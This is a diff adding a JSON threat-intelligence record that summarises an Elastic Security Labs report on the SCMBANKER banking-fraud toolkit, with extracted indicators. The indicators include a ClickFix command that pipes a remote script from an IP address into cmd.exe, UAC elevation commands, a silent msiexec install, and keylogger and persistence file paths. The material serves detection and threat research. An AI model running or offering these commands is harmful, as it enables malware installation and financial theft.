@@ -1,0 +1,67 @@
+{
+ "id": "2026-07-08-elastic-labs-clickfix-to-cash-out-anatomy-of-a-mexican-banking-fraud-toolkit",
+ "source": "elastic-labs",
+ "sourceName": "Elastic Security Labs",
+ "title": "ClickFix to Cash-Out: Anatomy of a Mexican Banking-Fraud Toolkit",
+ "url": "https://www.elastic.co/security-labs/threat-command/mexican-banking-fraud-scmbanker-ref6045",
+ "published": "2026-07-08",
+ "summary": "Elastic Security Labs tracks REF6045, an active operator-assisted banking fraud operation targeting customers of Mexican banks, fintech, payment processors, and cryptocurrency exchanges.",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /c curl -k http://68.211.161.46/validation.txt | cmd.exe & exit # CIoudfIare Google Verificación Segura (Version 2025.5755)",
+   "program": "cmd.exe",
+   "section": "SCMBANKER's execution chain"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net session >nul 2>&1",
+   "program": "net.exe",
+   "section": "UAC consent fatigue loop"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -Command \"Start-Process '%~f0' -Verb RunAs\"",
+   "program": "powershell.exe",
+   "section": "UAC consent fatigue loop"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Users\\Public\\run.vbs",
+   "section": "SCMBANKER's persistence: registry Run key and startup folder"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Users\\Public\\key.ps1",
+   "section": "SCMBANKER's keylogging module"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "msiexec /i \"hosts.msi\" /quiet /norestart",
+   "program": "msiexec.exe",
+   "section": "How does the operator get hands-on access to a victim's machine?"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "attrib +h +s \"C:\\Users\\Public\"",
+   "program": "attrib.exe",
+   "section": "How does the operator get hands-on access to a victim's machine?"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKLM\\SOFTWARE\\WOW6432Node\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\{F6688BD5-2126-4F4F-A484-1D05781479B9}",
+   "section": "How does the operator get hands-on access to a victim's machine?"
+  }
+ ]
+}
